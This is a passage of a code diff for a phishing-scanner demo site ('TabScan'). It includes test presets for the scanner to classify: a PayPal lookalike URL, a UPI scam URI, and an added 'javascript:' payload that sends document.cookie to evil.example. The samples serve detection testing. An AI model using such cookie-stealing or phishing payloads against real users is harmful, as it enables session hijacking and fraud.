@@ -1,1092 +1,1089 @@
 (function () {
   "use strict";
 
-  const {
-    MODEL_VERSION,
-    NVIDIA_MODELS,
-    analyzeScan,
-    applyLoopingFeedback,
-    applyUserFeedback,
-    buildVaultZip,
-    createEmptyOnlineModel,
-    localSimpleSummary,
-    summarizeScan,
-  } = globalThis.TabScanEngine;
+  const Engine = globalThis.TabScanEngine || null;
+  const QrLibs = globalThis.TabScanQrLibs || null;
 
-  const { decodeQrRgba, qrToCanvas } = globalThis.TabScanQrLibs;
+  const STORAGE_KEY = "tabscan_web_demo_v2";
+  const REDUCED_MOTION = window.matchMedia("(prefers-reduced-motion: reduce)").matches;
 
-const STORAGE_KEY = "tabscan_web_demo_v1";
-
-const PRESETS = {
-  "chatgpt-qr": {
-    mode: "qr",
-    payload: "https://devansh1723.github.io/my-phishing-site/",
-    anchor: "",
-  },
-  "paypal-spoof": {
-    mode: "link",
-    payload: "https://paypa1-account-verify.top/login?session=expire",
-    anchor: "PayPal Billing Security",
-  },
-  "upi-scam": {
-    mode: "qr",
-    payload: "upi://pay?pa=refund-support@ybl&pn=Instant%20Cashback&am=4999&cu=INR&tn=Claim%20Prize",
-    anchor: "",
-  },
-  "wifi-open": {
-    mode: "qr",
-    payload: "WIFI:T:nopass;S:Airport_Free_WiFi;;",
-    anchor: "",
-  },
-  shortener: {
-    mode: "link",
-    payload: "https://bit.ly/3xVerifyAccountNow",
-    anchor: "Urgent Account Verification",
-  },
-  "safe-google": {
-    mode: "link",
-    payload: "https://www.google.com/",
-    anchor: "Google Search",
-  },
-};
-
-const BROWSER_URLS = {
-  chrome: "chrome://extensions",
-  edge: "edge://extensions",
-  brave: "brave://extensions",
-  arc: "arc://extensions",
-};
-
-const state = {
-  onlineModel: createEmptyOnlineModel(),
-  patterns: [],
-  allowlistDomains: [],
-  history: [],
-  sandboxMode: "qr",
-  currentAnalysis: null,
-  hudMode: "unsafe",
-  hudDismissed: false,
-  camStream: null,
-  camTimer: null,
-  camDetector: null,
-  camLastRaw: "",
-  camLastScanAt: 0,
-  camRecent: [],
-  currentCamAnalysis: null,
-  repVerdictFilter: "all",
-  repSourceFilter: "all",
-  repTab: "history",
-  repSearch: "",
-  settings: {
-    autoScan: true,
-    quietSafe: true,
-    loopMl: true,
-  },
-};
-
-function $(id) {
-  return document.getElementById(id);
-}
-
-function escapeHtml(text) {
-  return String(text ?? "")
-    .replace(/&/g, "&amp;")
-    .replace(/</g, "&lt;")
-    .replace(/>/g, "&gt;")
-    .replace(/"/g, "&quot;")
-    .replace(/'/g, "&#39;");
-}
-
-function verdictLabel(verdict) {
-  if (verdict === "dangerous") return "UNSAFE";
-  if (verdict === "caution") return "SUSPICIOUS";
-  return "SAFE";
-}
-
-function isHttpOpenable(url) {
-  if (!url) return false;
-  try {
-    const parsed = new URL(url);
-    return parsed.protocol === "http:" || parsed.protocol === "https:";
-  } catch {
-    return false;
-  }
-}
-
-function getOpenableTarget(analysis) {
-  if (!analysis) return "";
-  const candidate = analysis.resolvedUrl || analysis.payload?.url || analysis.displayTarget || analysis.rawContent;
-  return isHttpOpenable(candidate) ? candidate : "";
-}
-
-function openScanInNewTab(analysis, statusEl = null) {
-  const url = getOpenableTarget(analysis);
-  if (!url) {
-    if (statusEl) {
-      statusEl.textContent = "This payload is not an http(s) web URL (e.g. Wi-Fi or payment URI), so browser tab launch is skipped.";
-    }
-    return;
-  }
-  window.open(url, "_blank", "noopener,noreferrer");
-}
-
-function saveDemoState() {
-  try {
-    localStorage.setItem(
-      STORAGE_KEY,
-      JSON.stringify({
-        onlineModel: state.onlineModel,
-        patterns: state.patterns.slice(0, 60),
-        allowlistDomains: state.allowlistDomains.slice(0, 40),
-        history: state.history.slice(0, 30),
-        settings: state.settings,
-      }),
-    );
-  } catch {
-    // Ignore storage quota errors in private browsing.
-  }
-}
-
-function seedInitialData() {
-  try {
-    const raw = localStorage.getItem(STORAGE_KEY);
-    if (raw) {
-      const parsed = JSON.parse(raw);
-      if (parsed?.onlineModel && Array.isArray(parsed?.history) && parsed.history.length > 0) {
-        state.onlineModel = parsed.onlineModel;
-        state.patterns = Array.isArray(parsed.patterns) ? parsed.patterns : [];
-        state.allowlistDomains = Array.isArray(parsed.allowlistDomains) ? parsed.allowlistDomains : [];
-        state.history = parsed.history;
-        if (parsed.settings) state.settings = { ...state.settings, ...parsed.settings };
-        return;
-      }
-    }
-  } catch {
-    // Fall back to fresh seeded records.
-  }
-
-  const seeds = [
-    { source: "qr", rawContent: "https://devansh1723.github.io/my-phishing-site/", anchorText: "" },
-    { source: "link", rawContent: "https://paypa1-account-verify.top/login", anchorText: "PayPal Billing" },
-    { source: "qr", rawContent: "WIFI:T:nopass;S:Airport_Free_WiFi;;", anchorText: "" },
-    { source: "link", rawContent: "https://www.google.com/", anchorText: "Google Search" },
-  ];
-
-  for (const item of seeds) {
-    const base = analyzeScan(
-      { ...item, allowlistDomains: state.allowlistDomains },
-      state.onlineModel,
-    );
-    const looped = applyLoopingFeedback(
-      base,
-      state.patterns,
-      state.allowlistDomains,
-      state.onlineModel,
-    );
-    state.patterns = looped.updatedPatterns;
-    state.onlineModel = looped.updatedModel;
-    state.history.push({ ...looped.analysis, lastSeenAt: Date.now() });
-  }
-  saveDemoState();
-}
-
-function recordScan(input) {
-  const base = analyzeScan(
-    {
-      ...input,
-      allowlistDomains: state.allowlistDomains,
+  const PRESETS = {
+    "chatgpt-qr": {
+      mode: "qr",
+      payload: "https://devansh1723.github.io/my-phishing-site/",
+      anchor: "",
     },
-    state.onlineModel,
-  );
-  let finalAnalysis = base;
-  if (state.settings.loopMl) {
-    const looped = applyLoopingFeedback(
-      base,
-      state.patterns,
-      state.allowlistDomains,
-      state.onlineModel,
-    );
-    finalAnalysis = looped.analysis;
-    state.patterns = looped.updatedPatterns;
-    state.onlineModel = looped.updatedModel;
-  }
-
-  const stamped = { ...finalAnalysis, lastSeenAt: Date.now() };
-  const dedupIdx = state.history.findIndex(
-    (entry) => entry.rawContent === stamped.rawContent && entry.source === stamped.source,
-  );
-  if (dedupIdx >= 0) {
-    state.history.splice(dedupIdx, 1);
-  }
-  state.history.unshift(stamped);
-  if (state.history.length > 40) state.history.length = 40;
-  saveDemoState();
-  renderReplica();
-  return stamped;
-}
-
-/* ============================================================================
-   PARALLAX ENGINE, SCROLL PROGRESS, STICKY PIPELINE & 3D TILT CARDS
-============================================================================ */
-function initMotionsAndParallax() {
-  const reduced = window.matchMedia("(prefers-reduced-motion: reduce)").matches;
-  const progressEl = $("scroll-progress");
-  const stickyNav = $("sticky-nav");
-  const navDepthPill = $("nav-depth-pill");
-  const marqueeTrack = $("scroll-marquee-track");
-  const pipelineFill = $("pipeline-progress-fill");
-
-  const cpOrb1 = $("cp-orb-1");
-  const cpOrb2 = $("cp-orb-2");
-  const cpOrb3 = $("cp-orb-3");
-  const cpOrb4 = $("cp-orb-4");
-  const cpRing1 = $("cp-ring-1");
-  const cpRing2 = $("cp-ring-2");
-
-  const parallaxEls = Array.from(
-    document.querySelectorAll("[data-parallax-y], [data-parallax-x], [data-parallax-scale], [data-parallax-rotate]"),
-  );
-  const perspectiveEls = Array.from(
-    document.querySelectorAll(".section-head, .editorial-head, .sandbox-grid, .cam-grid, .vault-showcase-grid, .sky-cta-banner"),
-  );
-  const arcCards = Array.from(document.querySelectorAll(".arc-card"));
-  const revealEls = Array.from(document.querySelectorAll(".reveal-section"));
-  const pipelinePills = Array.from(document.querySelectorAll(".pipeline-pill[data-step]"));
-  const stepCards = Array.from(document.querySelectorAll("[data-step-card]"));
-  const sectionsNav = [
-    { id: "top", label: "Hero" },
-    { id: "about", label: "About" },
-    { id: "downloads", label: "Downloads" },
-    { id: "how-it-works", label: "Pipeline" },
-    { id: "sandbox", label: "Sandbox" },
-    { id: "camera-scanner", label: "Camera" },
-    { id: "history", label: "Vault" },
-    { id: "future-scope", label: "Roadmap" },
-  ]
-    .map((item) => ({ ...item, el: $(item.id) }))
-    .filter((item) => item.el);
-
-  revealEls.forEach((el) => el.classList.add("is-visible"));
-
-  // Animated count-up metrics in About Bento cards
-  const countEls = Array.from(document.querySelectorAll("[data-count-to]"));
-  const animateCounter = (el) => {
-    if (el.dataset.counted === "1") return;
-    el.dataset.counted = "1";
-    const target = Number.parseFloat(el.dataset.countTo || "0");
-    const suffix = el.dataset.countSuffix || "";
-    if (reduced || !Number.isFinite(target) || target <= 0) {
-      el.textContent = `${target}${suffix}`;
-      return;
-    }
-    const start = performance.now();
-    const duration = 950;
-    const step = (now) => {
-      const t = Math.min(1, (now - start) / duration);
-      const eased = 1 - Math.pow(1 - t, 3);
-      const val = Math.round(target * eased);
-      el.textContent = `${val}${suffix}`;
-      if (t < 1) {
-        window.requestAnimationFrame(step);
-      } else {
-        el.textContent = `${target}${suffix}`;
-      }
-    };
-    window.requestAnimationFrame(step);
+    "paypal-spoof": {
+      mode: "link",
+      payload: "https://paypa1-account-verify.top/login?session=expire",
+      anchor: "PayPal Billing Security",
+    },
+    "upi-scam": {
+      mode: "qr",
+      payload: "upi://pay?pa=refund-support@ybl&pn=Instant%20Cashback&am=4999&cu=INR&tn=Claim%20Prize",
+      anchor: "",
+    },
+    "wifi-open": {
+      mode: "qr",
+      payload: "WIFI:T:nopass;S:Airport_Free_WiFi;;",
+      anchor: "",
+    },
+    shortener: {
+      mode: "link",
+      payload: "https://bit.ly/3xVerifyAccountNow",
+      anchor: "Urgent Account Verification",
+    },
+    "script-xss": {
+      mode: "qr",
+      payload: "javascript:fetch('https://evil.example/steal?c='+document.cookie)",
+      anchor: "",
+    },
+    "safe-google": {
+      mode: "link",
+      payload: "https://www.google.com/",
+      anchor: "Google Search",
+    },
   };
 
-  if ("IntersectionObserver" in window && countEls.length > 0) {
-    const cntObs = new IntersectionObserver(
-      (entries) => {
-        for (const entry of entries) {
-          if (entry.isIntersecting) {
-            animateCounter(entry.target);
+  const state = {
+    onlineModel: Engine ? Engine.createEmptyOnlineModel() : { totalObserved: 0, feedbackUpdates: 0 },
+    patterns: [],
+    allowlistDomains: [],
+    history: [],
+    sandboxMode: "qr",
+    currentAnalysis: null,
+    activeFeatureIdx: 0,
+    activeTechIdx: 0,
+    vaultFilter: "all",
+    vaultSearch: "",
+    camStream: null,
+    camTimer: null,
+    camDetector: null,
+    camLastRaw: "",
+    camLastScanAt: 0,
+    camRecent: [],
+    currentCamAnalysis: null,
+  };
+
+  function $(id) {
+    return document.getElementById(id);
+  }
+
+  function escapeHtml(value) {
+    return String(value ?? "")
+      .replace(/&/g, "&amp;")
+      .replace(/</g, "&lt;")
+      .replace(/>/g, "&gt;")
+      .replace(/"/g, "&quot;")
+      .replace(/'/g, "&#39;");
+  }
+
+  function verdictLabel(verdict) {
+    if (verdict === "dangerous") return "UNSAFE";
+    if (verdict === "caution") return "SUSPICIOUS";
+    return "SAFE";
+  }
+
+  function isHttpOpenable(url) {
+    if (!url) return false;
+    try {
+      const parsed = new URL(url);
+      return parsed.protocol === "http:" || parsed.protocol === "https:";
+    } catch {
+      return false;
+    }
+  }
+
+  function getOpenableTarget(analysis) {
+    if (!analysis) return "";
+    const candidate = analysis.resolvedUrl || analysis.payload?.url || analysis.displayTarget || analysis.rawContent;
+    return isHttpOpenable(candidate) ? candidate : "";
+  }
+
+  function openTargetSafely(analysis) {
+    const target = getOpenableTarget(analysis);
+    if (!target) return;
+    if (
+      analysis.verdict === "dangerous" &&
+      !window.confirm(`TabScan flagged this target as UNSAFE (${analysis.score}/100):\n\n${target}\n\nOpen in a new tab anyway?`)
+    ) {
+      return;
+    }
+    window.open(target, "_blank", "noopener,noreferrer");
+  }
+
+  function downloadBlob(blob, filename) {
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement("a");
+    a.href = url;
+    a.download = filename;
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+    window.setTimeout(() => URL.revokeObjectURL(url), 1000);
+  }
+
+  /* ==========================================================================
+     1. GLOBAL SCROLL PROGRESS, STICKY NAV, MOBILE DRAWER & MOTION EFFECTS
+     ========================================================================== */
+  function initGlobalChrome() {
+    const progressEl = $("scroll-progress");
+    const stickyNav = $("sticky-nav");
+    const navDepthPill = $("nav-depth-pill");
+    const parallaxEls = Array.from(document.querySelectorAll("[data-parallax-y]"));
+
+    const sections = [
+      { id: "top", label: "Hero" },
+      { id: "overview", label: "Overview" },
+      { id: "features", label: "Features" },
+      { id: "tech-stack", label: "Tech Stack" },
+      { id: "testbench", label: "Testbench" },
+      { id: "downloads-preview", label: "Downloads" },
+    ]
+      .map((item) => ({ ...item, el: $(item.id) }))
+      .filter((item) => item.el);
+
+    const onScroll = () => {
+      const y = window.scrollY || window.pageYOffset || 0;
+      const vh = Math.max(1, window.innerHeight || 800);
+      const maxScroll = Math.max(1, document.documentElement.scrollHeight - vh);
+      const pct = Math.min(100, Math.max(0, (y / maxScroll) * 100));
+
+      if (progressEl) {
+        progressEl.style.width = `${pct.toFixed(1)}%`;
+      }
+      if (stickyNav) {
+        stickyNav.classList.toggle("is-visible", y > 260);
+      }
+      if (navDepthPill && sections.length > 0) {
+        let label = sections[0].label;
+        for (const s of sections) {
+          if (s.el.getBoundingClientRect().top <= vh * 0.38) {
+            label = s.label;
           }
         }
-      },
-      { threshold: 0.25 },
-    );
-    countEls.forEach((el) => cntObs.observe(el));
-  }
+        navDepthPill.textContent = `${Math.round(pct)}% \u2022 ${label}`;
+      }
 
-  let targetScrollY = window.scrollY || window.pageYOffset || 0;
-  let smoothScrollY = targetScrollY;
-  let prevSmoothY = targetScrollY;
-  let rafId = 0;
+      if (!REDUCED_MOTION) {
+        for (const el of parallaxEls) {
+          const factor = Number.parseFloat(el.dataset.parallaxY || "0");
+          const offset = Math.min(vh, y) * factor * -0.35;
+          el.style.translate = `0px ${offset.toFixed(1)}px`;
+        }
+      }
+    };
 
-  const renderFrame = () => {
-    rafId = 0;
-    const vh = Math.max(1, window.innerHeight || 800);
-    const docHeight = Math.max(1, document.documentElement.scrollHeight - vh);
+    window.addEventListener("scroll", onScroll, { passive: true });
+    window.addEventListener("resize", onScroll, { passive: true });
+    onScroll();
 
-    if (reduced) {
-      smoothScrollY = targetScrollY;
+    // Reveal observer + animated counters
+    const revealEls = Array.from(document.querySelectorAll(".reveal"));
+    if ("IntersectionObserver" in window) {
+      const revObs = new IntersectionObserver(
+        (entries) => {
+          for (const entry of entries) {
+            if (entry.isIntersecting) {
+              entry.target.classList.add("is-in");
+              revObs.unobserve(entry.target);
+            }
+          }
+        },
+        { threshold: 0.12 },
+      );
+      revealEls.forEach((el) => revObs.observe(el));
     } else {
-      smoothScrollY += (targetScrollY - smoothScrollY) * 0.16;
-      if (Math.abs(targetScrollY - smoothScrollY) < 0.25) {
-        smoothScrollY = targetScrollY;
-      }
+      revealEls.forEach((el) => el.classList.add("is-in"));
     }
 
-    const scrollVel = smoothScrollY - prevSmoothY;
-    prevSmoothY = smoothScrollY;
-    const globalProgress = Math.min(1, Math.max(0, smoothScrollY / docHeight));
-    const pct = globalProgress * 100;
-
-    document.documentElement.style.setProperty("--scroll-p", globalProgress.toFixed(4));
-    if (progressEl) {
-      progressEl.style.width = `${pct.toFixed(2)}%`;
-    }
-
-    if (stickyNav) {
-      stickyNav.classList.toggle("is-visible", targetScrollY > 360);
-    }
-
-    if (navDepthPill && sectionsNav.length > 0) {
-      let currentLabel = sectionsNav[0].label;
-      const probeY = vh * 0.36;
-      for (const s of sectionsNav) {
-        if (s.el.getBoundingClientRect().top <= probeY) {
-          currentLabel = s.label;
-        }
+    const countEls = Array.from(document.querySelectorAll("[data-count-to]"));
+    const animateCount = (el) => {
+      if (el.dataset.counted === "1") return;
+      el.dataset.counted = "1";
+      const target = Number.parseFloat(el.dataset.countTo || "0");
+      const suffix = el.dataset.countSuffix || "";
+      if (REDUCED_MOTION || !Number.isFinite(target)) {
+        el.textContent = `${target}${suffix}`;
+        return;
       }
-      navDepthPill.textContent = `${Math.round(pct)}% \u2022 ${currentLabel}`;
-    }
-
-    if (!reduced) {
-      // 1. Continuous top-to-bottom atmospheric backdrop field (0.0 -> 1.0)
-      if (cpOrb1) {
-        cpOrb1.style.translate = `${(Math.sin(globalProgress * Math.PI * 2) * 70).toFixed(1)}px ${(globalProgress * -vh * 0.38).toFixed(1)}px`;
-        cpOrb1.style.scale = (1 + Math.sin(globalProgress * Math.PI) * 0.14).toFixed(3);
-      }
-      if (cpOrb2) {
-        cpOrb2.style.translate = `${(-Math.cos(globalProgress * Math.PI * 1.5) * 65).toFixed(1)}px ${(globalProgress * -vh * 0.52).toFixed(1)}px`;
-      }
-      if (cpOrb3) {
-        cpOrb3.style.translate = `${(globalProgress * 110).toFixed(1)}px ${((1 - globalProgress) * 90 - 45).toFixed(1)}px`;
-      }
-      if (cpOrb4) {
-        cpOrb4.style.translate = `${(-globalProgress * 95).toFixed(1)}px ${(Math.sin(globalProgress * Math.PI * 3) * 48).toFixed(1)}px`;
-      }
-      if (cpRing1) {
-        cpRing1.style.translate = `${(Math.sin(globalProgress * Math.PI * 2) * 32).toFixed(1)}px ${(globalProgress * -vh * 0.25).toFixed(1)}px`;
-        cpRing1.style.rotate = `${(globalProgress * 220).toFixed(1)}deg`;
-      }
-      if (cpRing2) {
-        cpRing2.style.translate = `${(-Math.sin(globalProgress * Math.PI * 2) * 28).toFixed(1)}px ${(globalProgress * -vh * 0.18).toFixed(1)}px`;
-        cpRing2.style.rotate = `${(-globalProgress * 180).toFixed(1)}deg`;
-      }
-
-      // 2. Viewport-normalized parallax layers ([data-parallax-*])
-      for (const el of parallaxEls) {
-        const py = Number.parseFloat(el.dataset.parallaxY || "0");
-        const px = Number.parseFloat(el.dataset.parallaxX || "0");
-        const ps = Number.parseFloat(el.dataset.parallaxScale || "0");
-        const pr = Number.parseFloat(el.dataset.parallaxRotate || "0");
-        const rect = el.getBoundingClientRect();
-        const centerOffset = rect.top + rect.height * 0.5 - vh * 0.5;
-        const clamped = Math.max(-vh * 1.2, Math.min(vh * 1.2, centerOffset));
-        const norm = clamped / vh;
-
-        if (py !== 0 || px !== 0) {
-          const ty = clamped * py * -0.34;
-          const tx = clamped * px * 0.28;
-          el.style.translate = `${tx.toFixed(1)}px ${ty.toFixed(1)}px`;
-        }
-        if (ps !== 0) {
-          const sc = Math.max(0.86, Math.min(1.12, 1 - Math.abs(norm) * ps * 1.35));
-          el.style.scale = sc.toFixed(3);
-        }
-        if (pr !== 0) {
-          const deg = (norm * pr * 55 + smoothScrollY * 0.05).toFixed(2);
-          el.style.rotate = `${deg}deg`;
-        }
-      }
-
-      // 3. 3D Hero Card Arc fan-out on scroll
-      const arcSpread = Math.min(1.4, Math.max(-0.4, smoothScrollY / (vh * 0.8)));
-      arcCards.forEach((card, idx) => {
-        const distFromCenter = idx - 3;
-        const dx = distFromCenter * arcSpread * 11;
-        const dy = Math.abs(distFromCenter) * arcSpread * -9;
-        card.style.translate = `${dx.toFixed(1)}px ${dy.toFixed(1)}px`;
-      });
-
-      // 4. Continuous 3D scroll tilt on major section frames (never hides content)
-      for (const el of perspectiveEls) {
-        const rect = el.getBoundingClientRect();
-        const norm = Math.max(-1, Math.min(1, (rect.top + rect.height * 0.5 - vh * 0.5) / vh));
-        const rx = (-norm * 3.0).toFixed(2);
-        el.style.transform = `perspective(1200px) rotateX(${rx}deg)`;
-      }
-
-      // 5. Velocity-reactive marquee scrub + dynamic skewX on wrapper
-      if (marqueeTrack) {
-        const velSkew = Math.max(-3.5, Math.min(3.5, scrollVel * -0.09));
-        marqueeTrack.style.translate = `${(-(smoothScrollY * 0.22) % 360).toFixed(1)}px 0`;
-        if (marqueeTrack.parentElement) {
-          marqueeTrack.parentElement.style.transform = `skewX(${velSkew.toFixed(2)}deg)`;
-        }
-      }
-    }
-
-    // 6. Sticky pipeline active step + continuous progress fill bar
-    if (stepCards.length > 0 && pipelinePills.length > 0) {
-      let activeIdx = 0;
-      const anchorY = vh * 0.4;
-      stepCards.forEach((card, idx) => {
-        if (card.getBoundingClientRect().top <= anchorY) {
-          activeIdx = idx;
-        }
-      });
-      pipelinePills.forEach((pill, idx) => {
-        pill.classList.toggle("is-active", idx === activeIdx);
-      });
-      if (pipelineFill) {
-        const firstRect = stepCards[0].getBoundingClientRect();
-        const lastRect = stepCards[stepCards.length - 1].getBoundingClientRect();
-        const totalSpan = Math.max(1, lastRect.bottom - firstRect.top);
-        const passed = Math.max(0, Math.min(totalSpan, anchorY - firstRect.top));
-        const fillPct = Math.max(18, Math.min(100, (passed / totalSpan) * 100));
-        pipelineFill.style.height = `${fillPct.toFixed(1)}%`;
-      }
-    }
-
-    if (!reduced && (Math.abs(targetScrollY - smoothScrollY) >= 0.25 || Math.abs(scrollVel) > 0.15)) {
-      rafId = window.requestAnimationFrame(renderFrame);
-    }
-  };
-
-  const scheduleFrame = () => {
-    targetScrollY = window.scrollY || window.pageYOffset || 0;
-    if (!rafId) {
-      rafId = window.requestAnimationFrame(renderFrame);
-    }
-  };
-
-  window.addEventListener("scroll", scheduleFrame, { passive: true });
-  window.addEventListener("resize", scheduleFrame, { passive: true });
-  renderFrame();
-
-  if (!reduced) {
-    // Spotlight glow + 3D tilt on cards
-    document.querySelectorAll(".bento-card, .browser-dl-card, .step-card, .tech-card").forEach((card) => {
-      card.addEventListener("pointermove", (e) => {
-        const rect = card.getBoundingClientRect();
-        const localX = e.clientX - rect.left;
-        const localY = e.clientY - rect.top;
-        card.style.setProperty("--mx", `${localX.toFixed(1)}px`);
-        card.style.setProperty("--my", `${localY.toFixed(1)}px`);
-        if (card.classList.contains("tilt-card")) {
-          const x = localX / Math.max(1, rect.width) - 0.5;
-          const y = localY / Math.max(1, rect.height) - 0.5;
-          const rx = (-y * 5.5).toFixed(2);
-          const ry = (x * 6.5).toFixed(2);
-          card.style.transform = `perspective(900px) rotateX(${rx}deg) rotateY(${ry}deg) translateY(-3px)`;
-        }
-      });
-      card.addEventListener("pointerleave", () => {
-        if (card.classList.contains("tilt-card")) {
-          card.style.transform = "";
-        }
-      });
-    });
-
-    // Magnetic buttons
-    document.querySelectorAll("[data-magnetic]").forEach((btn) => {
-      btn.addEventListener("pointermove", (e) => {
-        const rect = btn.getBoundingClientRect();
-        const x = (e.clientX - (rect.left + rect.width * 0.5)) * 0.22;
-        const y = (e.clientY - (rect.top + rect.height * 0.5)) * 0.28;
-        btn.style.transform = `translate3d(${x.toFixed(1)}px, ${y.toFixed(1)}px, 0)`;
-      });
-      btn.addEventListener("pointerleave", () => {
-        btn.style.transform = "";
-      });
-    });
-  }
-}
-
-/* ============================================================================
-   HERO SHOWCASE PREVIEW (Compact X-Dismissible HUD + Open)
-============================================================================ */
-const HERO_SCENARIOS = {
-  unsafe: {
-    qrValue: "https://devansh1723.github.io/my-phishing-site/",
-    caption: "Embedded GitHub Pages phish lure auto-scanned",
-    badge: "UNSAFE • 14/100",
-    cls: "is-dangerous",
-    pillCls: "dangerous",
-    title: "Multi-tenant phishing lure detected",
-    target: "https://devansh1723.github.io/my-phishing-site/",
-    reasons: [
-      "Multi-tenant page host (github.io) serving phishing URL pattern",
-      "TabScan-ML-v3.0 flagged 92% probability — automatically saved to Loop ML",
-    ],
-  },
-  safe: {
-    qrValue: "https://www.google.com/",
-    caption: "Verified Google domain scanned silently",
-    badge: "SAFE • 99/100",
-    cls: "is-safe",
-    pillCls: "safe",
-    title: "Verified safe destination",
-    target: "https://www.google.com/",
-    reasons: [],
-  },
-  spoof: {
-    qrValue: "https://paypa1-account-verify.top/signin",
-    caption: "Disguised PayPal billing link caught before click",
-    badge: "UNSAFE • 9/100",
-    cls: "is-dangerous",
-    pillCls: "dangerous",
-    title: "Concatenated brand spoofing + high-risk TLD",
-    target: "https://paypa1-account-verify.top/signin",
-    reasons: [
-      "Lookalike brand token (`paypa1`) targeting PayPal credentials",
-      "Low-reputation `.top` TLD with urgency path keywords",
-    ],
-  },
-};
-
-function renderHeroShowcase() {
-  const data = HERO_SCENARIOS[state.hudMode] || HERO_SCENARIOS.unsafe;
-  const qrCanvas = $("hero-qr-canvas");
-  if (qrCanvas) {
-    qrToCanvas(qrCanvas, data.qrValue, 112);
-  }
-  $("hero-qr-caption-sub").textContent = data.caption;
-
-  document.querySelectorAll("[data-hud-mode]").forEach((btn) => {
-    const active = btn.dataset.hudMode === state.hudMode;
-    btn.classList.toggle("active", active);
-    btn.classList.toggle("is-active", active);
-  });
-
-  const hudCard = $("hero-hud-card");
-  const silentBanner = $("hero-hud-silent");
-  const restoreBtn = $("hero-hud-restore");
-
-  if (state.hudMode === "safe") {
-    hudCard.hidden = true;
-    silentBanner.hidden = false;
-    restoreBtn.hidden = true;
-    return;
-  }
-
-  silentBanner.hidden = true;
-  if (state.hudDismissed) {
-    hudCard.hidden = true;
-    restoreBtn.hidden = false;
-  } else {
-    hudCard.hidden = false;
-    restoreBtn.hidden = true;
-    hudCard.className = `hud-preview-card ${data.cls}`;
-    const badge = $("hero-hud-badge");
-    badge.className = `verdict-pill ${data.pillCls}`;
-    badge.textContent = data.badge;
-    $("hero-hud-title").textContent = data.title;
-    $("hero-hud-target").textContent = data.target;
-    $("hero-hud-reasons").innerHTML = data.reasons.map((r) => `<li>${escapeHtml(r)}</li>`).join("");
-  }
-}
-
-function initHeroShowcase() {
-  document.querySelectorAll("[data-hud-mode]").forEach((btn) => {
-    btn.addEventListener("click", () => {
-      state.hudMode = btn.dataset.hudMode;
-      state.hudDismissed = false;
-      renderHeroShowcase();
-    });
-  });
-
-  $("hero-hud-close")?.addEventListener("click", () => {
-    state.hudDismissed = true;
-    renderHeroShowcase();
-  });
-
-  $("hero-hud-restore")?.addEventListener("click", () => {
-    state.hudDismissed = false;
-    renderHeroShowcase();
-  });
-
-  $("hero-hud-open")?.addEventListener("click", () => {
-    const target = HERO_SCENARIOS[state.hudMode]?.target;
-    if (isHttpOpenable(target)) window.open(target, "_blank", "noopener,noreferrer");
-  });
-
-  $("hero-hud-open-safe")?.addEventListener("click", () => {
-    const target = HERO_SCENARIOS.safe.target;
-    if (isHttpOpenable(target)) window.open(target, "_blank", "noopener,noreferrer");
-  });
-
-  renderHeroShowcase();
-}
-
-/* ============================================================================
-   LIVE SAFETY + LOOPING FEEDBACK SANDBOX
-============================================================================ */
-function renderSandboxAnalysis(analysis) {
-  state.currentAnalysis = analysis;
-  const payloadEl = $("sandbox-payload");
-  const qrWrap = $("sandbox-qr-preview-wrap");
-  const qrCanvas = $("sandbox-qr-canvas");
-
-  if (qrWrap && qrCanvas) {
-    qrWrap.hidden = state.sandboxMode !== "qr";
-    if (state.sandboxMode === "qr") {
-      qrToCanvas(qrCanvas, analysis.rawContent || payloadEl.value || "https://github.com", 156);
-    }
-  }
-
-  const fields = analysis.payload?.fields || {};
-  const fieldEntries = Object.entries(fields);
-  $("sandbox-fields-list").innerHTML = fieldEntries.length
-    ? fieldEntries
-        .map(
-          ([k, v]) =>
-            `<div class="decoded-row"><span>${escapeHtml(k)}</span><code>${escapeHtml(v)}</code></div>`,
-        )
-        .join("")
-    : `<div class="empty-hint">Standard URL payload (${escapeHtml(analysis.payload?.label || "Link")}).</div>`;
-
-  const badge = $("sandbox-verdict-badge");
-  badge.className = `verdict-pill ${analysis.verdict}`;
-  badge.textContent = verdictLabel(analysis.verdict);
-
-  $("sandbox-score-num").textContent = `${analysis.score} / 100`;
-  $("sandbox-headline").textContent = analysis.headline;
-  $("sandbox-target-url").textContent = analysis.resolvedUrl || analysis.displayTarget || analysis.rawContent;
-
-  const openBtn = $("sandbox-open-tab-btn");
-  openBtn.disabled = !getOpenableTarget(analysis);
-
-  const ml = analysis.mlAssessment || {
-    modelVersion: MODEL_VERSION,
-    scamProbability: Math.max(5, 100 - analysis.score),
-    confidence: "Medium",
-    trustedDomainMatch: false,
-  };
-  const prob = Math.min(100, Math.max(0, Math.round(ml.scamProbability)));
-  $("sandbox-model-ver").textContent = ml.modelVersion || MODEL_VERSION;
-  $("sandbox-ml-prob").textContent = `${prob}%`;
-  const meter = $("sandbox-risk-meter");
-  meter.style.width = `${prob}%`;
-  meter.className = `meter-fill ${analysis.verdict}`;
-  $("sandbox-ml-conf").textContent = ml.confidence || "High";
-  $("sandbox-domain-match").textContent = ml.trustedDomainMatch ? "Verified Root Trust" : "Unverified / Heuristic Check";
-
-  const reasonsEl = $("sandbox-reasons-list");
-  if (analysis.reasons?.length) {
-    reasonsEl.innerHTML = analysis.reasons
-      .map(
-        (r) =>
-          `<li class="reason-item sev-${escapeHtml(r.severity || "medium")}"><strong>${escapeHtml(r.title)}</strong><span>${escapeHtml(r.detail)}</span></li>`,
-      )
-      .join("");
-  } else {
-    reasonsEl.innerHTML = `<li class="reason-item sev-safe"><strong>Clean signal profile</strong><span>No spoofing tokens, dangerous schemes, or sketchy multi-tenant lures detected.</span></li>`;
-  }
-
-  $("sandbox-ai-summary").textContent = localSimpleSummary(analysis);
-  $("sandbox-loop-status").textContent = `Loop state: ${state.onlineModel.totalObserved || 0} observed (${state.onlineModel.feedbackUpdates || 0} user corrections) • ${state.patterns.length} learned patterns.`;
-}
-
-function runSandbox() {
-  const raw = ($("sandbox-payload").value || "").trim();
-  if (!raw) return;
-  const anchorText = ($("sandbox-anchor").value || "").trim();
-  const analysis = recordScan({
-    source: state.sandboxMode,
-    rawContent: raw,
-    anchorText,
-  });
-  renderSandboxAnalysis(analysis);
-}
-
-function downloadBlob(blob, filename) {
-  const url = URL.createObjectURL(blob);
-  const a = document.createElement("a");
-  a.href = url;
-  a.download = filename;
-  document.body.appendChild(a);
-  a.click();
-  a.remove();
-  window.setTimeout(() => URL.revokeObjectURL(url), 1000);
-}
-
-function initSandbox() {
-  const modelSelect = $("nvidia-model-select");
